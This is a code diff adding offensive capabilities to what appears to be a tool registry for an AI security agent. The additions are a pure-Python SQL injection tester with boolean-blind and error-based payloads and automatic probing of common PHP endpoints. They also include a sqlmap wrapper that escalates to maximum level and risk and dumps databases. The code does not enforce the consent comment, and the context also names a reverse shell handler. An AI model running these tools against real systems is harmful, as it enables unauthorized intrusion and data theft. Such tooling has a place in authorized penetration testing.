@@ -2096,6 +2096,198 @@ def create_registry() -> ToolRegistry:
 # All tools require explicit user consent (authorized targets only).
 # ──────────────────────────────────────────────────────────────────────────────
 
+
+# ─────────────────────────────────────────────────────────────────────────────────
+# PRE-FLIGHT & EXPLOITATION HELPERS
+# ─────────────────────────────────────────────────────────────────────────────────
+
+COMMON_INJECTABLE_PATHS: list[str] = [
+    "/listproducts.php?cat=1",
+    "/product.php?id=1",
+    "/cat.php?id=1",
+    "/news.php?id=1",
+    "/article.php?id=1",
+    "/item.php?id=1",
+    "/showimage.php?file=test",
+    "/index.php?id=1",
+    "/search.php?query=test",
+    "/view.php?id=1",
+    "/page.php?id=1",
+    "/read.php?id=1",
+    "/detail.php?id=1",
+    "/show.php?id=1",
+    "/content.php?id=1",
+]
+
+
+async def _check_target_reachable(url: str, timeout: float = 6.0) -> dict:
+    """Quick DNS + HTTP reachability check before running expensive tools."""
+    import urllib.error
+    import urllib.request
+    if not url.startswith("http"):
+        url = f"http://{url}"
+    parsed = urlparse(url)
+    host = parsed.hostname or url.split("/")[0]
+    try:
+        socket.gethostbyname(host)
+    except socket.gaierror:
+        return {
+            "reachable": False, "url": url,
+            "error": f"DNS resolution failed: host '{host}' does not exist",
+            "suggestion": (
+                "Target domain does not exist. Use a known vulnerable test site:\n"
+                "  testphp.vulnweb.com  — Acunetix demo (SQLi, XSS, LFI)\n"
+                "  demo.testfire.net    — IBM demo bank app\n"
+                "  juice-shop.herokuapp.com — OWASP Juice Shop"
+            ),
+        }
+    try:
+        req = urllib.request.Request(url, headers={"User-Agent": "Mozilla/5.0 (KaliAI Security Scanner)"})
+        with urllib.request.urlopen(req, timeout=timeout) as resp:
+            return {"reachable": True, "status_code": resp.status, "url": url}
+    except urllib.error.HTTPError as e:
+        return {"reachable": True, "status_code": e.code, "url": url}
+    except Exception as e:
+        return {
+            "reachable": False, "url": url, "error": str(e),
+            "suggestion": "Target may be offline or behind a firewall. Try testphp.vulnweb.com.",
+        }
+
+
+async def _discover_injectable_endpoint(base_url: str, timeout: float = 5.0) -> str | None:
+    """Try common injectable paths on the base URL and return the first HTTP 200 URL."""
+    import urllib.request
+    import urllib.error
+    if not base_url.startswith("http"):
+        base_url = f"http://{base_url}"
+    parsed = urlparse(base_url)
+    root = f"{parsed.scheme}://{parsed.netloc}"
+    for path in COMMON_INJECTABLE_PATHS:
+        candidate = root + path
+        try:
+            req = urllib.request.Request(candidate, headers={"User-Agent": "Mozilla/5.0"})
+            with urllib.request.urlopen(req, timeout=timeout) as resp:
+                if resp.status == 200:
+                    return candidate
+        except Exception:
+            continue
+    return None
+
+
+async def _python_sqli_test(url: str) -> dict:
+    """
+    Pure-Python SQL injection tester - no sqlmap needed.
+    Tests boolean-blind and error-based SQLi on URL parameters.
+    """
+    import urllib.parse
+    import urllib.request
+    import urllib.error
+    parsed = urlparse(url)
+    if not parsed.query:
+        return {"injectable": False, "url": url, "reason": "No query parameters to test"}
+    params = dict(urllib.parse.parse_qsl(parsed.query))
+    base = f"{parsed.scheme}://{parsed.netloc}{parsed.path}"
+    BOOLEAN_PAIRS = [
+        ("' OR '1'='1' --", "' OR '1'='2' --"),
+        ("1 OR 1=1", "1 OR 1=2"),
+        ("1' AND '1'='1", "1' AND '1'='2"),
+        ("' OR 1=1--", "' OR 1=2--"),
+    ]
+    ERROR_PAYLOADS = ["'", "''", "1'", '1"']
+    ERROR_SIGS = [
+        "sql", "mysql", "syntax error", "warning:", "you have an error",
+        "ora-", "pg_query", "sqlite", "odbc", "pdo", "sqlstate", "unterminated",
+    ]
+    confirmed, evidence = [], []
+
+    def _fetch(test_url: str):
+        try:
+            req = urllib.request.Request(test_url, headers={"User-Agent": "Mozilla/5.0"})
+            with urllib.request.urlopen(req, timeout=8) as r:
+                return r.read(8000).decode("utf-8", errors="replace"), r.status
+        except urllib.error.HTTPError as e:
+            return e.read(2000).decode("utf-8", errors="replace"), e.code
+        except Exception as ex:
+            return str(ex), 0
+
+    for param in params:
+        # 1. Error-based detection
+        for ep in ERROR_PAYLOADS:
+            test_params = dict(params)
+            test_params[param] = ep
+            test_url = base + "?" + urllib.parse.urlencode(test_params)
+            body, _ = _fetch(test_url)
+            bl = body.lower()
+            for sig in ERROR_SIGS:
+                if sig in bl:
+                    confirmed.append(param)
+                    evidence.append({"param": param, "payload": ep, "type": "error-based", "signature": sig, "url": test_url})
+                    break
+            else:
+                continue
+            break
+        # 2. Boolean-blind detection
+        if param not in confirmed:
+            for tp, fp in BOOLEAN_PAIRS:
+                true_p = dict(params)
+                true_p[param] = tp
+                false_p = dict(params)
+                false_p[param] = fp
+                tb, _ = _fetch(base + "?" + urllib.parse.urlencode(true_p))
+                fb, _ = _fetch(base + "?" + urllib.parse.urlencode(false_p))
+                if abs(len(tb) - len(fb)) > 100:
+                    confirmed.append(param)
+                    evidence.append({"param": param, "true_payload": tp, "false_payload": fp, "type": "boolean-blind", "true_len": len(tb), "false_len": len(fb), "url": base + "?" + urllib.parse.urlencode(true_p)})
+                    break
+    return {
+        "injectable": bool(confirmed),
+        "url": url,
+        "confirmed_params": confirmed,
+        "evidence": evidence,
+        "total_params_tested": len(params),
+    }
+
+
+async def _target_check(args: dict) -> dict:
+    """Pre-flight DNS + HTTP reachability check for any target."""
+    target = args.get("target", "localhost")
+    url = target if target.startswith("http") else f"http://{target}"
+    result = await _check_target_reachable(url)
+    if result["reachable"]:
+        result["message"] = f"Target {url} is ONLINE (HTTP {result.get('status_code', '?')})"
+    else:
+        result["message"] = f"Target {url} UNREACHABLE: {result.get('error', '')}"
+    return result
+
+
+async def _http_sqli_test(args: dict) -> dict:
+    """Pure-Python SQL injection tester - works without sqlmap installed."""
+    target = args.get("target", "localhost")
+    url = target if target.startswith("http") else f"http://{target}"
+    reach = await _check_target_reachable(url)
+    if not reach["reachable"]:
+        return {
+            "tool": "http_sqli_test", "injectable": False, "url": url,
+            "error": reach.get("error", "Target unreachable"),
+            "suggestion": reach.get("suggestion", ""),
+        }
+    parsed = urlparse(url)
+    if not parsed.query:
+        disc = await _discover_injectable_endpoint(url)
+        if disc:
+            result = await _python_sqli_test(disc)
+            result["tool"] = "http_sqli_test"
+            result["auto_discovered_url"] = disc
+            return result
+        return {
+            "tool": "http_sqli_test", "injectable": False, "url": url,
+            "reason": "No query params in URL and no injectable endpoints discovered on common paths",
+        }
+    result = await _python_sqli_test(url)
+    result["tool"] = "http_sqli_test"
+    return result
+
+
 async def _real_sqlmap_exploit(args: dict[str, Any]) -> dict[str, Any]:
     """SQLMap exploitation — dump databases, tables, data from confirmed SQLi targets."""
     target = args.get("target", "localhost")
@@ -2108,22 +2300,46 @@ async def _real_sqlmap_exploit(args: dict[str, Any]) -> dict[str, Any]:
         flags = flags.split()
     start = time.monotonic()
 
-    # Hard check: sqlmap must be installed for real exploitation
-    if not _find_binary("sqlmap"):
+    # ── STEP 0: Pre-flight reachability check ──────────────────────────────────
+    reach = await _check_target_reachable(url)
+    if not reach["reachable"]:
         return {
             "tool": "sqlmap_exploit", "mock": False, "target": target, "action": action,
             "sqli_confirmed": False, "databases": [], "tables": [], "dumped": [],
-            "error": "sqlmap is NOT installed on this system.",
-            "install_hint": "Install with: sudo apt update && sudo apt install sqlmap",
-            "stdout": "Cannot dump databases — sqlmap binary not found on PATH.",
-            "scan_time": "0.0s", "exit_code": -1,
+            "error": reach.get("error", "Target unreachable"),
+            "suggestion": reach.get("suggestion", ""),
+            "stdout": f"Pre-flight check failed: {reach.get('error', 'unreachable')}\n{reach.get('suggestion', '')}",
+            "scan_time": f"{round(time.monotonic() - start, 2)}s", "exit_code": -1,
         }
 
+    # ── STEP 1: Auto-discover injectable endpoint if URL has no params ─────────
+    parsed_url = urlparse(url)
+    if not parsed_url.query and action == "dbs":
+        discovered = await _discover_injectable_endpoint(url)
+        if discovered:
+            logger.info("sqlmap_exploit: auto-discovered injectable endpoint: %s", discovered)
+            url = discovered
+        else:
+            # Try root URL with forms crawl anyway — sqlmap will crawl for forms
+            logger.info("sqlmap_exploit: no specific endpoint found, will crawl from root: %s", url)
+
+    # ── STEP 2: Check sqlmap binary ────────────────────────────────────────────
+    if not _find_binary("sqlmap"):
+        # Fallback: pure-Python SQLi test
+        logger.info("sqlmap not found — falling back to pure-Python SQLi test on %s", url)
+        py_result = await _python_sqli_test(url)
+        py_result["tool"] = "sqlmap_exploit"
+        py_result["fallback"] = "sqlmap_not_installed"
+        py_result["install_hint"] = "Install sqlmap: sudo apt update && sudo apt install sqlmap"
+        return py_result
+
+    # ── STEP 3: Build sqlmap command ───────────────────────────────────────────
     base_cmd = [
         "sqlmap", "-u", url, "--batch",
         "--level=3", "--risk=2",
         "--forms", "--crawl=2",
         "--threads=4", "--random-agent",
+        "--retry=3", "--timeout=10",
         "--output-dir=/tmp/sqlmap_kali_ai",
     ]
 
@@ -2144,6 +2360,31 @@ async def _real_sqlmap_exploit(args: dict[str, Any]) -> dict[str, Any]:
     cmd = base_cmd + action_flags + flags
     stdout, stderr, code = await _run_tool_subprocess(cmd, timeout=300)
     elapsed = round(time.monotonic() - start, 2)
+
+    # ── STEP 4: If no results on discovered URL, retry with common endpoints ───
+    if code != 0 or ("no parameter(s) found" in stdout.lower() or "critical" in stdout.lower()):
+        retried_url = None
+        for path in COMMON_INJECTABLE_PATHS:
+            if path in url:
+                continue  # already tried this
+            parsed = urlparse(url)
+            candidate = f"{parsed.scheme}://{parsed.netloc}{path}"
+            reach2 = await _check_target_reachable(candidate, timeout=4.0)
+            if reach2["reachable"]:
+                retried_url = candidate
+                break
+        if retried_url:
+            logger.info("sqlmap_exploit: retrying with endpoint %s", retried_url)
+            retry_cmd = ["sqlmap", "-u", retried_url, "--batch",
+                         "--level=5", "--risk=3", "--dbs",
+                         "--threads=4", "--random-agent",
+                         "--retry=2", "--timeout=10",
+                         "--output-dir=/tmp/sqlmap_kali_ai"]
+            retry_stdout, retry_stderr, retry_code = await _run_tool_subprocess(retry_cmd, timeout=240)
+            if len(retry_stdout) > len(stdout):
+                stdout = retry_stdout + "\n[RETRY on " + retried_url + "]\n" + stdout
+                stderr = retry_stderr
+                code = retry_code
 
     databases, tables_found, dumped_data = [], [], []
     for line in stdout.splitlines():
@@ -2701,6 +2942,66 @@ def _register_redteam_tools(registry: "ToolRegistry") -> None:
             timeout=120,
         ),
         _real_reverse_shell_handler,
+    )
+
+    # 9. Target Check (pre-flight reachability)
+    registry.register(
+        ToolDefinition(
+            id="target_check",
+            name="Target Reachability Check",
+            description=(
+                "Pre-flight DNS resolution and HTTP reachability check for any target. "
+                "Verifies a host is online before running expensive tools like sqlmap or metasploit. "
+                "Use FIRST before any exploitation or scan to avoid wasting time on offline targets. "
+                "Returns: reachable=True/False, HTTP status code, error message if offline, "
+                "and suggestions for alternative test targets."
+            ),
+            category=ToolCategory.RECONNAISSANCE,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "target": {
+                        "type": "string",
+                        "description": "Target URL or hostname (e.g. http://testphp.vulnweb.com or acunetix-art.com)",
+                    },
+                },
+                "required": ["target"],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.LOW,
+            timeout=15,
+        ),
+        _target_check,
+    )
+
+    # 10. Pure-Python SQLi Test (no sqlmap needed)
+    registry.register(
+        ToolDefinition(
+            id="http_sqli_test",
+            name="HTTP SQL Injection Tester (Pure Python)",
+            description=(
+                "Test for SQL injection vulnerabilities using pure Python — no sqlmap required. "
+                "Tests boolean-blind and error-based SQLi on URL parameters by comparing responses. "
+                "Automatically discovers common injectable endpoints if the base URL has no query params. "
+                "Use as fallback when sqlmap is not installed, or for quick initial SQLi confirmation. "
+                "Works on any URL with ?param=value format."
+            ),
+            category=ToolCategory.EXPLOITATION,
+            input_schema={
+                "type": "object",
+                "properties": {
+                    "target": {
+                        "type": "string",
+                        "description": "Target URL (e.g. http://testphp.vulnweb.com/listproducts.php?cat=1)",
+                    },
+                },
+                "required": ["target"],
+            },
+            status=ToolStatus.AVAILABLE,
+            risk_level=RiskLevel.MEDIUM,
+            timeout=60,
+        ),
+        _http_sqli_test,
     )
 
 
